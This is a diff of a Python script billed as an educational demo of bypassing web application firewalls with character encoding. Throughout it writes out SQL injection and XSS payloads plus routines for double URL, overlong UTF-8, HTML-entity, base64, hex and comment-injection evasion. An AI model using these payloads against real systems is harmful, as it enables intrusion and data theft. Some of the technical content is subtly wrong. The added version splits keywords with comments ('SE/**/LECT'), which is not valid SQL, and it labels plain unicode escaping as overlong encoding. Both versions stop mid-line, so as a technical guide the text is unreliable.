@@ -1,100 +1,97 @@
 """
 Today I Learned Example: Bypassing WAFs via Character Encoding
-Date: 2026-12-03
+Date: 2026-12-14
 """
 
 # Educational Script: Bypassing WAFs via Character Encoding
-# ============================================================
+# =============================================================
 # PURPOSE: Demonstrates how Web Application Firewalls (WAFs) can be
 # bypassed using various character encoding techniques. This knowledge
 # is essential for security professionals performing penetration testing
-# and for developers building more robust WAF rules.
+# and for developers who build WAF rules to understand their weaknesses.
 #
-# LEGAL NOTICE: Use only on systems you own or have explicit written
-# permission to test. Unauthorized testing is illegal.
+# WHEN TO USE: During authorized penetration tests, WAF rule validation,
+# and security research to identify encoding blind spots in WAF configurations.
 #
 # BEST PRACTICES:
-# - Always obtain written authorization before testing
-# - Document all findings and report to the system owner
+# - Only use on systems you own or have explicit written permission to test
+# - Document all findings and report to the appropriate security team
 # - Use this knowledge to IMPROVE defenses, not to attack systems
+# - Always follow responsible disclosure practices
 
 import urllib.parse
 import html
+import base64
 import codecs
-import binascii
 
-# ── Technique 1: URL Encoding ────────────────────────────────────────────────
-# WAFs often look for literal strings like "SELECT", "UNION", "<script>".
-# URL-encoding characters converts them to %XX hex form.
-# A naive WAF checking for raw keywords will miss encoded variants.
+# --- Demonstration payload (SQL Injection pattern for educational purposes) ---
+# In a real WAF bypass test, this represents a payload a WAF might block
+PAYLOAD = "SELECT * FROM users WHERE id=1 OR 1=1"
 
-def url_encode_payload(payload: str) -> str:
-    """Percent-encodes every character in the payload (full encoding)."""
-    return "".join(f"%{ord(c):02X}" for c in payload)
+print("=" * 65)
+print("WAF Bypass via Character Encoding - Educational Demonstration")
+print("=" * 65)
+print(f"\n[*] Original Payload:\n    {PAYLOAD}\n")
 
-# ── Technique 2: Double URL Encoding ─────────────────────────────────────────
-# Some WAFs decode a URL once before inspecting it.
-# Double-encoding means the WAF sees %2527 → decodes to %27 (still encoded)
-# so the literal quote never appears at inspection time.
+# --- Technique 1: URL Encoding ---
+# WAFs often inspect raw HTTP parameters but may miss double-encoded values.
+# Single URL encoding is usually caught; double encoding exploits WAFs that
+# decode only once before pattern matching.
+url_encoded = urllib.parse.quote(PAYLOAD)
+double_url_encoded = urllib.parse.quote(url_encoded)  # Encode the already-encoded string
 
-def double_url_encode(payload: str) -> str:
-    """Encodes each character, then encodes the '%' sign again."""
-    single = url_encode_payload(payload)
-    return single.replace("%", "%25")
+print("[1] URL Encoding:")
+print(f"    Single : {url_encoded}")
+print(f"    Double : {double_url_encoded}\n")
 
-# ── Technique 3: HTML Entity Encoding ────────────────────────────────────────
-# Relevant in reflected/stored XSS contexts inside HTML.
-# Browsers interpret &lt; as '<', but a WAF scanning raw bytes may not.
+# --- Technique 2: HTML Entity Encoding ---
+# Some WAFs operate at the HTML layer. HTML entities like &#83; (S) or
+# &amp; may pass through WAF inspection but get decoded by the browser/parser.
+html_encoded = html.escape(PAYLOAD)
+# Manual numeric HTML entity encoding for deeper evasion
+numeric_entities = "".join(f"&#{ord(c)};" for c in PAYLOAD)
 
-def html_entity_encode(payload: str) -> str:
-    """Converts characters to named/numeric HTML entities."""
-    return "".join(f"&#{ord(c)};" for c in payload)
+print("[2] HTML Entity Encoding:")
+print(f"    Named   : {html_encoded}")
+print(f"    Numeric : {numeric_entities}\n")
 
-# ── Technique 4: Unicode / UTF-8 Overlong Encoding ───────────────────────────
-# Some parsers accept non-standard UTF-8 sequences that map to ASCII values.
-# Example: '/' can be represented as %C0%AF in overlong UTF-8.
-# NOTE: Modern systems reject overlongs per RFC 3629, but legacy apps may not.
+# --- Technique 3: Unicode / UTF-8 Overlong Encoding ---
+# Some WAFs normalize ASCII but miss Unicode representations of the same chars.
+# \u0053 == 'S', \u0045 == 'E', etc. Browsers and SQL parsers may accept these.
+unicode_encoded = PAYLOAD.encode("unicode_escape").decode("ascii")
+# Hex Unicode format (\uXXXX) for each character
+hex_unicode = "".join(f"\\u{ord(c):04x}" for c in PAYLOAD)
 
-OVERLONG_MAP = {
-    "'": "%C0%A7",   # overlong UTF-8 for 0x27
-    "/": "%C0%AF",   # overlong UTF-8 for 0x2F
-    ".": "%C0%AE",   # overlong UTF-8 for 0x2E
-    " ": "%C0%A0",   # overlong UTF-8 for 0x20
-}
+print("[3] Unicode Encoding:")
+print(f"    Escape  : {unicode_encoded}")
+print(f"    Hex     : {hex_unicode}\n")
 
-def overlong_utf8_encode(payload: str) -> str:
-    """Replaces select chars with their overlong UTF-8 percent-encoded form."""
-    return "".join(OVERLONG_MAP.get(c, c) for c in payload)
+# --- Technique 4: Base64 Encoding ---
+# Some injection points (e.g., JSON APIs, XML fields) accept base64 data.
+# A WAF scanning raw parameter values won't see the SQL if it's base64-encoded
+# and decoded server-side before being used in a query.
+b64_encoded = base64.b64encode(PAYLOAD.encode()).decode()
+b64_decoded_check = base64.b64decode(b64_encoded).decode()  # Verify round-trip
 
-# ── Technique 5: Mixed Case + Comment Injection ───────────────────────────────
-# SQL keywords are case-insensitive. Inserting inline SQL comments /**/ breaks
-# simple string-match rules while keeping the query semantically valid.
+print("[4] Base64 Encoding:")
+print(f"    Encoded : {b64_encoded}")
+print(f"    Decoded : {b64_decoded_check}\n")
 
-def sql_obfuscate(payload: str) -> str:
-    """Alternates case and injects SQL comments to evade keyword detection."""
-    result = ""
-    for i, c in enumerate(payload):
-        result += c.upper() if i % 2 == 0 else c.lower()
-    # Insert /**/ between SQL keywords as an additional bypass layer
-    return result.replace(" ", "/**/")
+# --- Technique 5: Hex Encoding ---
+# SQL databases (MySQL, MSSQL) accept hex-encoded strings directly.
+# e.g., 0x53454c454354 == 'SELECT' in MySQL. WAFs checking for the keyword
+# 'SELECT' in plaintext will miss the hex representation.
+hex_encoded = PAYLOAD.encode().hex()
+hex_prefixed = "0x" + hex_encoded  # MySQL-style hex literal
 
-# ── Technique 6: Hex Encoding for SQL ────────────────────────────────────────
-# MySQL/MSSQL accept hex literals (0x41 = 'A'). A WAF looking for string
-# literals in quotes won't match hex-encoded equivalents.
+print("[5] Hex Encoding (SQL context):")
+print(f"    Raw Hex : {hex_encoded}")
+print(f"    MySQL   : {hex_prefixed}\n")
 
-def sql_hex_encode(value: str) -> str:
-    """Converts a string to its SQL hex literal representation."""
-    hex_val = binascii.hexlify(value.encode()).decode()
-    return f"0x{hex_val}"
+# --- Technique 6: Mixed Case + Comment Injection ---
+# Simple keyword-based WAFs are case-sensitive or miss SQL comment breaks.
+# MySQL treats /**/ as whitespace; alternating case defeats naive regex rules.
+mixed_case = "SeLeCt * FrOm users WhErE id=1 Or 1=1"
+comment_injected = "SE/**/LECT/**/ * FR/**/OM users WH/**/ERE id=1 O/**/R 1=1"
 
-# ── Demonstration ─────────────────────────────────────────────────────────────
-
-if __name__ == "__main__":
-    sql_payload  = "' OR 1=1 --"
-    xss_payload  = "<script>alert('xss')</script>"
-
-    print("=" * 60)
-    print("WAF BYPASS VIA CHARACTER ENCODING — EDUCATIONAL DEMO")
-    print("=" * 60)
-
-    print(f"\n[Original
+print("[6] Mixed Case + SQL Comment Injection:")
